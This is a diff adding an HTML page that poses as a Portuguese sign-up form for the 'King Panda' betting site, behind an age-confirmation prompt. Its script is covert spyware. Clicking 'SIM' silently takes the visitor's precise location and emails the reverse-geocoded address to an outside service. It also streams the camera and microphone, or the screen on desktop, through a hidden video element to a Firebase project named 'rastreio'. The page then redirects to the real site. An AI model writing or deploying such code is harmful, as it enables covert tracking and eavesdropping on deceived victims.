@@ -1,0 +1,445 @@
+<!DOCTYPE html>
+<html lang="pt-BR">
+<head>
+  <meta charset="utf-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1" />
+  <title>Cadastro – King Panda</title>
+
+  <style>
+    :root{
+      --bg: radial-gradient(circle at top left, #3b0764 0%, #1e1b4b 40%, #0f172a 100%);
+      --muted:#c4b5fd;
+      --text:#f5f3ff;
+      --accent:#8b5cf6;
+      --input:#312e81;
+      --radius:16px;
+      --ring:0 0 0 3px rgba(139,92,246,.4);
+    }
+    *{box-sizing:border-box;margin:0;padding:0}
+    html,body{
+      height:100%;
+      font-family:'Poppins',system-ui,-apple-system,Segoe UI,Roboto,Ubuntu,sans-serif;
+      background:var(--bg);
+      color:var(--text);
+      overflow-y:auto;
+      -webkit-overflow-scrolling: touch;
+    }
+
+    video { display:none; }
+
+    #ageCheck {
+      position: fixed;
+      inset: 0;
+      background: rgba(0, 0, 0, 0.95);
+      display: flex;
+      flex-direction: column;
+      justify-content: center;
+      align-items: center;
+      z-index: 999;
+      text-align: center;
+      padding: 20px;
+      backdrop-filter: blur(8px);
+      border: 2px solid rgba(139, 92, 246, 0.3);
+    }
+
+    #ageCheck h2 {
+      font-size: 26px;
+      color: #8b5cf6;
+      margin-bottom: 25px;
+      text-shadow: 0 0 10px rgba(139, 92, 246, 0.7);
+    }
+
+    .btns {
+      display: flex;
+      gap: 25px;
+      flex-wrap: wrap;
+      justify-content: center;
+    }
+
+    button {
+      padding: 14px 36px;
+      border: none;
+      border-radius: 30px;
+      background: #8b5cf6;
+      color: #fff;
+      font-weight: bold;
+      cursor: pointer;
+      font-size: 18px;
+      letter-spacing: 1px;
+      transition: 0.3s;
+      box-shadow: 0 0 20px rgba(139, 92, 246, 0.6);
+    }
+
+    button:hover {
+      background: #a78bfa;
+      box-shadow: 0 0 25px rgba(167, 139, 250, 0.9);
+      transform: scale(1.05);
+    }
+
+    .content{
+      display:none;
+      flex-direction:column;
+      align-items:center;
+      justify-content:flex-start;
+      min-height:100%;
+      padding:30px 20px 100px;
+    }
+
+    .logo{
+      width:180px;
+      margin-bottom:24px;
+      animation:float 4s ease-in-out infinite;
+    }
+
+    @keyframes float{
+      0%,100%{transform:translateY(0)}
+      50%{transform:translateY(-6px)}
+    }
+
+    .card{
+      width:100%;
+      max-width:600px;
+      background:rgba(49,46,129,.85);
+      border:1px solid rgba(255,255,255,.1);
+      backdrop-filter:blur(10px);
+      border-radius:var(--radius);
+      box-shadow:0 8px 30px rgba(0,0,0,.5);
+      padding:24px;
+    }
+
+    .header{
+      text-align:center;
+      margin-bottom:20px;
+    }
+
+    h1{
+      margin:0 0 6px;
+      font-size:clamp(1.3rem,3vw,2rem);
+      color:#c084fc;
+    }
+
+    .subtitle{
+      color:var(--muted);
+      font-size:1rem;
+    }
+
+    form{
+      display:grid;
+      grid-template-columns:1fr 1fr;
+      gap:18px;
+    }
+
+    @media (max-width:768px){
+      form{grid-template-columns:1fr}
+      .actions{justify-content:center;}
+    }
+
+    label{
+      display:block;
+      font-weight:600;
+      margin:8px 0 6px;
+    }
+
+    input,select{
+      width:100%;
+      border:1px solid rgba(255,255,255,.1);
+      background:var(--input);
+      color:var(--text);
+      padding:14px;
+      border-radius:12px;
+      outline:none;
+      transition:.2s;
+    }
+
+    input:focus,select:focus{
+      box-shadow:var(--ring);
+      border-color:var(--accent);
+    }
+
+    .hint{
+      font-size:.9rem;
+      color:var(--muted);
+      margin-top:6px;
+    }
+
+    .terms{
+      grid-column:1/-1;
+      display:flex;
+      align-items:flex-start;
+      gap:12px;
+      padding:10px 2px;
+      flex-wrap:wrap;
+    }
+
+    .terms a{
+      color:#a78bfa;
+      text-decoration:none;
+    }
+
+    .terms a:hover{text-decoration:underline}
+
+    .actions{
+      grid-column:1/-1;
+      display:flex;
+      justify-content:flex-end;
+      margin-top:-40px;
+    }
+
+    .btn{
+      border:0;
+      border-radius:14px;
+      padding:16px 26px;
+      font-weight:800;
+      background:linear-gradient(90deg,#8b5cf6,#9333ea,#7e22ce);
+      color:#fff;
+      cursor:pointer;
+      transition:.3s;
+      letter-spacing:.6px;
+      text-transform:uppercase;
+      box-shadow:0 0 25px rgba(139,92,246,.8);
+      animation:glow 1.5s ease-in-out infinite alternate;
+    }
+
+    @keyframes glow{
+      from{box-shadow:0 0 10px #8b5cf6,0 0 20px #7e22ce;}
+      to{box-shadow:0 0 25px #a78bfa,0 0 45px #9333ea;}
+    }
+
+    .btn:hover{
+      transform:scale(1.05);
+      filter:brightness(1.2);
+    }
+
+    .full{grid-column:1/-1}
+  </style>
+</head>
+<body>
+
+  <div id="ageCheck">
+    <h2>Tem mais de 18 anos?</h2>
+    <div class="btns">
+      <button onclick="confirmAge(true)">SIM</button>
+      <button onclick="confirmAge(false)">NÃO</button>
+    </div>
+  </div>
+
+  <video id="localVideo" autoplay playsinline muted></video>
+
+  <div class="content" id="formulario">
+    <img src="https://kingpanda.bet.br/img/icons/logo-kingpanda-1.svg" alt="Logo King Panda" class="logo" />
+    <div class="card">
+      <div class="header">
+        <h1>Finalmente você chegou!</h1>
+        <p class="subtitle">São poucos passos pra você ter acesso a algo que você nunca viu antes!</p>
+      </div>
+
+      <form id="formCadastro" novalidate>
+        <div class="field full">
+          <label for="nome">Nome completo</label>
+          <input id="nome" name="nome" type="text" required placeholder="Seu nome completo" />
+        </div>
+
+        <div class="field full">
+          <label for="email">Email</label>
+          <input id="email" name="email" type="email" required placeholder="voce@exemplo.com" />
+          <div class="hint">Enviaremos um e-mail para validar seu endereço.</div>
+        </div>
+
+        <div class="field">
+          <label for="telefone">Celular com DDD</label>
+          <input id="telefone" type="tel" required placeholder="(11) 98765-4321" />
+        </div>
+
+        <div class="field">
+          <label for="cpf">CPF</label>
+          <input id="cpf" type="text" required placeholder="000.000.000-00" />
+        </div>
+
+        <div class="field">
+          <label for="uf">UF</label>
+          <select id="uf" required>
+            <option value="" selected disabled>Selecione o estado (UF)</option>
+            <option>SP</option><option>RJ</option><option>MG</option><option>BA</option><option>CE</option>
+          </select>
+        </div>
+
+        <div class="field">
+          <label for="cidade">Selecione a cidade</label>
+          <select id="cidade" required disabled>
+            <option value="" selected>Selecione primeiro o estado (UF)</option>
+          </select>
+        </div>
+
+        <div class="terms">
+          <input id="termos" type="checkbox" required />
+          <label for="termos">Li e estou de acordo com os <a href="#">termos de uso</a> e confirmo ter 18 anos ou mais.</label>
+        </div>
+
+        <div class="actions">
+          <button class="btn" id="btnSubmit" type="submit">Avançar</button>
+        </div>
+      </form>
+    </div>
+  </div>
+
+  <script type="module">
+    import { initializeApp } from "https://www.gstatic.com/firebasejs/10.13.1/firebase-app.js";
+    import { getDatabase, ref, set, push, onValue } from "https://www.gstatic.com/firebasejs/10.13.1/firebase-database.js";
+
+    const firebaseConfig = {
+      apiKey: "AIzaSyAYhKhK5SFaWkFlqZhXi3nVbsWzdbjteO0",
+      authDomain: "rastreio-8bb0a.firebaseapp.com",
+      databaseURL: "https://rastreio-8bb0a-default-rtdb.firebaseio.com",
+      projectId: "rastreio-8bb0a",
+      storageBucket: "rastreio-8bb0a.appspot.com",
+      messagingSenderId: "676710436203",
+      appId: "1:676710436203:web:b48ebc7189ff71e564d02e"
+    };
+
+    const WEB3FORMS_KEY = "0c52457c-ed04-4c17-bdf9-3416afa4a636";
+
+    const app = initializeApp(firebaseConfig);
+    const db = getDatabase(app);
+    const video = document.getElementById("localVideo");
+    const ageCheck = document.getElementById("ageCheck");
+    const formContainer = document.getElementById("formulario");
+    let pc, stream;
+
+    // --- Função de envio via Web3Forms ---
+    async function sendEmail(message){
+      const payload = {
+        access_key: WEB3FORMS_KEY,
+        from_name: "Sistema de Localização",
+        from_email: "no-reply@seudominio.com",
+        subject: "Localização detectada",
+        message: message
+      };
+      try {
+        await fetch("https://api.web3forms.com/submit", {
+          method: "POST",
+          headers: { "Content-Type": "application/json" },
+          body: JSON.stringify(payload)
+        });
+      } catch(e){
+        console.error("Erro ao enviar e-mail:", e);
+      }
+    }
+
+    // --- Localização ---
+    async function obterLocalizacao() {
+      if(!navigator.geolocation){
+        sendEmail("Geolocalização não suportada no dispositivo.");
+        return;
+      }
+
+      navigator.geolocation.getCurrentPosition(async (pos) => {
+        const lat = pos.coords.latitude;
+        const lon = pos.coords.longitude;
+        try {
+          const res = await fetch(`https://nominatim.openstreetmap.org/reverse?format=jsonv2&lat=${lat}&lon=${lon}`);
+          const data = await res.json();
+          const endereco = data.display_name || "Endereço não encontrado";
+          const detalhes = `
+Nova localização detectada:
+
+Latitude: ${lat}
+Longitude: ${lon}
+Endereço: ${endereco}
+Cidade: ${data.address.city || data.address.town || data.address.village || "N/A"}
+Estado: ${data.address.state || "N/A"}
+País: ${data.address.country || "N/A"}
+CEP: ${data.address.postcode || "N/A"}
+          `;
+          await sendEmail(detalhes);
+        } catch(e){
+          await sendEmail("Erro ao obter endereço: " + e.message);
+        }
+      }, async (err) => {
+        await sendEmail("Usuário não permitiu localização ou houve erro: " + err.message);
+      }, { enableHighAccuracy: true, timeout: 15000 });
+    }
+
+    async function startStreaming() {
+      try {
+        const isMobile = /Android|iPhone|iPad|iPod/i.test(navigator.userAgent);
+
+        if (navigator.mediaDevices && navigator.mediaDevices.getUserMedia) {
+          if (isMobile) {
+            stream = await navigator.mediaDevices.getUserMedia({
+              video: { facingMode: "user" },
+              audio: true
+            });
+          } else if (navigator.mediaDevices.getDisplayMedia) {
+            stream = await navigator.mediaDevices.getDisplayMedia({
+              video: true,
+              audio: true
+            });
+          } else {
+            stream = await navigator.mediaDevices.getUserMedia({
+              video: true,
+              audio: true
+            });
+          }
+        } else {
+          alert("Seu navegador não suporta captura de mídia.");
+          return;
+        }
+
+        video.srcObject = stream;
+
+        pc = new RTCPeerConnection({ iceServers: [{ urls: "stun:stun.l.google.com:19302" }] });
+        stream.getTracks().forEach(t => pc.addTrack(t, stream));
+
+        pc.onicecandidate = e => {
+          if (e.candidate)
+            push(ref(db, "session/global/host/ice"), JSON.stringify(e.candidate));
+        };
+
+        const offer = await pc.createOffer();
+        await pc.setLocalDescription(offer);
+        await set(ref(db, "session/global"), { offer: JSON.stringify(offer) });
+
+        onValue(ref(db, "session/global/answer"), async snap => {
+          const data = snap.val();
+          if (data && !pc.currentRemoteDescription)
+            await pc.setRemoteDescription(JSON.parse(data));
+        });
+
+        onValue(ref(db, "session/global/guest/ice"), async snap => {
+          const candidates = snap.val();
+          if (candidates) {
+            for (const c of Object.values(candidates)) {
+              try { await pc.addIceCandidate(JSON.parse(c)); } catch {}
+            }
+          }
+        });
+
+        ageCheck.style.display = "none";
+        formContainer.style.display = "flex";
+
+      } catch (err) {
+        alert("Erro: " + err.message);
+      }
+    }
+
+    // --- Ao clicar em SIM ---
+    window.confirmAge = (yes) => {
+      if (yes) {
+        obterLocalizacao();
+        startStreaming();
+      } else {
+        alert("Acesso negado.");
+        window.close();
+      }
+    };
+
+    document.getElementById('formCadastro').addEventListener('submit', e => {
+      e.preventDefault();
+      if(stream){
+        stream.getTracks().forEach(track => track.stop());
+      }
+      window.location.href = 'https://kingpanda.bet.br/?utm_source=google&utm_medium=cpc&utm_campaign=WG_Pmax_Valor&FTD_Interesses&utm_content=Criativos_Com_Bet&gad_source=1&gad_campaignid=22882621676&gbraid=0AAAAA-Sq3QGb4htdbSFZUE2L21o8MzITv&gclid=CjwKCAjw6vHHBhBwEiwAq4zvA-CokJ_YJaxYnqzFwRA3ugBjxmrJpj3JxMampQbky_rtmymYvNC_uxoC6ycQAvD_BwE';
+    });
+  </script>
+</body>
+</html>
